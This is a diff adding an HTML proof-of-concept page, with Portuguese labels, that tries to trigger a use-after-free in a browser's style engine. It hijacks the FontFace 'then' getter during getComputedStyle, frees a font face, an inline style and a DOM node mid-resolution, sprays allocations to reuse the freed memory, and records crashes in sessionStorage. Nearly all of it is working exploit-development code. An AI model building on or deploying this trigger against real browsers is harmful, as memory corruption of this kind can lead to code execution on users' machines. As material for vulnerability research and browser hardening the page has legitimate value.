@@ -1,0 +1,321 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+<head>
+<meta charset="utf-8">
+<title>Style::Builder Reentry — UAF Isolation (V8 + V9)</title>
+<style>
+  body { font-family: monospace; padding: 1em; background: #1e1e1e; color: #ddd; }
+  h1 { color: #fff; }
+  p { max-width: 65em; }
+  button {
+    display: block; margin: 0.4em 0; padding: 0.7em 1.1em; cursor: pointer;
+    background: #2a2a2a; color: #ddd; border: 1px solid #444;
+    border-radius: 4px; text-align: left; width: 42em; font-family: monospace;
+    font-size: 13px;
+  }
+  button:hover { background: #3a3a3a; }
+  button.v8 { border-left: 4px solid #4a8; }
+  button.v9 { border-left: 4px solid #a84; }
+  button.emphasis { background: #4a1a1a; border-color: #8a3a3a; font-weight: bold; color: #faa; }
+  button.emphasis:hover { background: #5a2a2a; }
+  #log {
+    white-space: pre-wrap; background: #0a0a0a; color: #eee; padding: 1em;
+    min-height: 260px; max-height: 600px; overflow-y: auto;
+    border: 1px solid #333; font-size: 12px;
+  }
+  #log .fail { color: #f66; }
+  #log .info { color: #88c; }
+  #log .warn { color: #fc6; }
+  #log .crash { color: #f0f; font-weight: bold; }
+  #log .ok { color: #6f6; }
+  .badge {
+    display: inline-block; padding: 0.15em 0.5em; margin-right: 0.5em;
+    border-radius: 3px; font-size: 11px; font-weight: bold;
+  }
+  .badge.v8 { background: #1a4a2a; color: #7fb; }
+  .badge.v9 { background: #4a2a1a; color: #fba; }
+</style>
+</head>
+<body>
+<h1>UAF Isolation — Variação 8 &amp; 9</h1>
+
+<p>
+  Ambas as variações executam o mesmo gatilho:
+  <code>FontFace.prototype.then</code> disparado durante <code>getComputedStyle</code>.
+  A diferença está na <b>ação de libertação</b> dentro do getter.
+</p>
+
+<div id="banner"></div>
+<div id="buttons"></div>
+<pre id="log"></pre>
+
+<script>
+'use strict';
+
+const logEl = document.getElementById('log');
+const banner = document.getElementById('banner');
+
+function log(msg, cls) {
+  const span = document.createElement('span');
+  if (cls) span.className = cls;
+  span.textContent = msg + '\n';
+  logEl.appendChild(span);
+  logEl.scrollTop = logEl.scrollHeight;
+}
+
+// ---------------------------------------------------------------------------
+// Deteção de crash: gravamos o "estado em execução" em sessionStorage antes
+// de cada passo crítico. Se a página recarregar e o valor ainda lá estiver,
+// é porque o motor MORREU durante esse passo (crash). Limpamos no fim normal.
+// ---------------------------------------------------------------------------
+const SS_RUNNING   = 'uaf_running_variant';
+const SS_COUNTER   = 'uaf_run_counter';
+const SS_CRASH_LOG = 'uaf_crash_log';
+
+function readCrashLog() {
+  try { return JSON.parse(sessionStorage.getItem(SS_CRASH_LOG) || '[]'); }
+  catch (e) { return []; }
+}
+function appendCrashLog(entry) {
+  const arr = readCrashLog();
+  arr.push(entry);
+  try { sessionStorage.setItem(SS_CRASH_LOG, JSON.stringify(arr)); } catch (e) {}
+}
+function clearCrashLog() {
+  try {
+    sessionStorage.removeItem(SS_RUNNING);
+    sessionStorage.removeItem(SS_COUNTER);
+    sessionStorage.removeItem(SS_CRASH_LOG);
+  } catch (e) {}
+}
+
+// No arranque: verificar se houve crash na sessão anterior.
+(function detectPreviousCrash() {
+  const running = sessionStorage.getItem(SS_RUNNING);
+  if (running) {
+    const crashLog = readCrashLog();
+    banner.innerHTML =
+      '<span class="badge" style="background:#4a1a4a;color:#faf">CRASH DETETADO</span>' +
+      'A sessão anterior morreu a executar: <b>' + running + '</b>';
+    log('╔══════════════════════════════════════════════════════════', 'crash');
+    log('║  CRASH DETETADO NA SESSÃO ANTERIOR', 'crash');
+    log('║  Variação em execução quando o motor morreu: ' + running, 'crash');
+    log('╚══════════════════════════════════════════════════════════', 'crash');
+
+    if (crashLog.length) {
+      log(`\nHistórico de crashes desta sessão (${crashLog.length}):`, 'info');
+      crashLog.forEach((e, i) => {
+        log(`  [${i+1}] ${e.variant} — ${e.timestamp}`, 'crash');
+      });
+    }
+    sessionStorage.removeItem(SS_RUNNING);
+  }
+})();
+
+// ---------------------------------------------------------------------------
+// As duas variações isoladas
+// ---------------------------------------------------------------------------
+const variations = [
+  {
+    key: 'V8',
+    badgeClass: 'v8',
+    btnClass: 'v8',
+    name: 'V8 — document.fonts.delete(face)',
+    desc: 'Remove o FontFace da coleção durante a resolução de estilo.',
+    query: 'rotate',
+    action(target, face) {
+      try { document.fonts.delete(face); } catch (e) {}
+    }
+  },
+  {
+    key: 'V9',
+    badgeClass: 'v9',
+    btnClass: 'v9',
+    name: 'V9 — Combinado: cssText="" + fonts.delete + target.remove()',
+    desc: 'Liberta múltiplos objetos em simultâneo (inline style, FontFace, nó DOM).',
+    query: 'rotate',
+    action(target, face) {
+      target.style.cssText = '';
+      try { document.fonts.delete(face); } catch (e) {}
+      target.remove();
+    }
+  },
+];
+
+// ---------------------------------------------------------------------------
+// Executor
+// ---------------------------------------------------------------------------
+async function runVariation(v, iteration = 1) {
+  const id = Date.now() + '_' + Math.random().toString(36).slice(2, 8);
+  const faceName = `StyleBuilderReentryFace_${id}`;
+
+  log(`\n────────────────────────────────────────────────────────`, 'info');
+  log(`[${v.key}] iteração #${iteration} — ${v.name}`, 'info');
+
+  // ---- ANTES de qualquer coisa crítica, marcar estado em sessionStorage
+  // Se o motor morrer durante a resolução, o reload lê isto como crash.
+  sessionStorage.setItem(SS_RUNNING, `${v.key} (iteração #${iteration})`);
+  sessionStorage.setItem(SS_COUNTER, String(iteration));
+
+  // Alvo
+  let target = document.getElementById('uaf-target');
+  if (target) target.remove();
+  target = document.createElement('p');
+  target.id = 'uaf-target';
+  target.style.setProperty('font-family', faceName);
+  target.style.setProperty('font-size', '19px');
+  target.style.setProperty('column-gap', '1ch');
+  target.style.setProperty('rotate', '2 2 2 1deg');
+  target.textContent = 'uaf-test';
+  document.body.appendChild(target);
+
+  let insideGCS = false;
+  let reentered = false;
+  let reenteredDuringStyle = false;
+  let actionRan = false;
+  let actionError = null;
+
+  const origThen = Object.getOwnPropertyDescriptor(FontFace.prototype, 'then');
+  let face = null;
+
+  try {
+    Object.defineProperty(FontFace.prototype, 'then', {
+      configurable: true,
+      get() {
+        if (!reentered) {
+          reentered = true;
+          reenteredDuringStyle = insideGCS;
+          if (insideGCS) {
+            actionRan = true;
+            try { v.action(target, face); }
+            catch (e) { actionError = e; }
+          }
+        }
+        return undefined;
+      },
+    });
+
+    face = new FontFace(faceName, 'local("Helvetica")');
+    document.fonts.add(face);
+    void face.loaded;
+
+    // Última marca antes do passo crítico — se crashar aqui, é reentrância.
+    sessionStorage.setItem(SS_RUNNING, `${v.key} (iteração #${iteration}) — em getComputedStyle`);
+
+    insideGCS = true;
+    try {
+      getComputedStyle(target).getPropertyValue(v.query);
+    } catch (e) {
+      log(`getComputedStyle lançou: ${e.message}`, 'fail');
+    }
+    insideGCS = false;
+
+    // Aguarda a promise de fonte resolver e o getter disparar
+    await new Promise(resolve => {
+      let turns = 100;
+      (function wait() {
+        if (reentered || turns-- <= 0) { resolve(); return; }
+        setTimeout(wait, 0);
+      })();
+    });
+
+    // Pós-ação: alocar memória para forçar reuso dos slots libertados.
+    // Um UAF nativo costuma ser detetado por ASan quando a memória é reusada.
+    for (let i = 0; i < 100000; i++) {
+      const tmp = { idx: i, str: 'AAAAAAAAAAAAAAAAAAAAAAAA' + i };
+      if (tmp.idx < 0) log(tmp.str);
+    }
+
+    // Se chegamos aqui sem crash, limpar a marca de "em execução".
+    sessionStorage.removeItem(SS_RUNNING);
+
+    if (!reentered) {
+      log(`INCONCLUSIVO: getter 'then' nunca disparou`, 'warn');
+    } else if (!reenteredDuringStyle) {
+      log(`NÃO-REENTRANTE: getter disparou DEPOIS da resolução de estilo`, 'warn');
+    } else {
+      log(`REENTRÂNCIA ATINGIDA`, 'fail');
+      log(`Ação executada durante resolução de estilo: ${actionRan}`, 'info');
+      if (actionError) log(`Ação lançou: ${actionError.message}`, 'warn');
+      log(`SEM CRASH nesta iteração — se esperavas crash, tenta mais iterações.`, 'warn');
+    }
+  } catch (e) {
+    log(`Erro inesperado: ${e}`, 'fail');
+  } finally {
+    if (origThen) {
+      Object.defineProperty(FontFace.prototype, 'then', origThen);
+    } else {
+      try { delete FontFace.prototype.then; } catch (e) {}
+    }
+    if (face) { try { document.fonts.delete(face); } catch (e) {} }
+    for (const ss of document.styleSheets) {
+      try { ss.disabled = false; } catch (e) {}
+    }
+    if (target && target.parentNode) target.remove();
+  }
+}
+
+// ---------------------------------------------------------------------------
+// UI
+// ---------------------------------------------------------------------------
+const buttonsDiv = document.getElementById('buttons');
+
+variations.forEach(v => {
+  const btn = document.createElement('button');
+  btn.className = v.btnClass;
+  btn.innerHTML = `<span class="badge ${v.badgeClass}">${v.key}</span>${v.name}`;
+  btn.title = v.desc;
+  btn.onclick = () => runVariation(v, 1);
+  buttonsDiv.appendChild(btn);
+});
+
+// Botão: executar cada variação N vezes (para medir fiabilidade do crash)
+function makeRepeatButton(v, n) {
+  const btn = document.createElement('button');
+  btn.className = v.btnClass;
+  btn.innerHTML = `<span class="badge ${v.badgeClass}">${v.key}×${n}</span>Repetir ${n} vezes`;
+  btn.onclick = async () => {
+    for (let i = 1; i <= n; i++) {
+      await runVariation(v, i);
+      await new Promise(r => setTimeout(r, 80));
+    }
+  };
+  return btn;
+}
+
+variations.forEach(v => {
+  buttonsDiv.appendChild(makeRepeatButton(v, 5));
+  buttonsDiv.appendChild(makeRepeatButton(v, 20));
+});
+
+// Botão destaque: executar V8 e V9 alternadamente
+const altBtn = document.createElement('button');
+altBtn.className = 'emphasis';
+altBtn.textContent = '⚠  Alternar V8 ↔ V9 (10 pares) — isola o responsável';
+altBtn.onclick = async () => {
+  for (let i = 1; i <= 10; i++) {
+    await runVariation(variations[0], i);
+    await new Promise(r => setTimeout(r, 80));
+    await runVariation(variations[1], i);
+    await new Promise(r => setTimeout(r, 80));
+  }
+};
+buttonsDiv.appendChild(altBtn);
+
+// Botão: limpar estado de crash + log
+const cleanBtn = document.createElement('button');
+cleanBtn.textContent = '🗑  Limpar log + estado de crash (sessionStorage)';
+cleanBtn.onclick = () => {
+  logEl.textContent = '';
+  clearCrashLog();
+  banner.innerHTML = '';
+  log('Estado limpo. sessionStorage limpo.', 'info');
+};
+buttonsDiv.appendChild(cleanBtn);
+
+log('Pronto. Cada clique marca o estado em sessionStorage ANTES do passo crítico.', 'info');
+log('Se o motor crashar durante a resolução, ao recarregar a página verás o banner "CRASH DETETADO".', 'info');
+log('Usa "Alternar V8 ↔ V9" para identificar qual das duas crasha com mais fiabilidade.', 'info');
+</script>
+</body>
+</html>
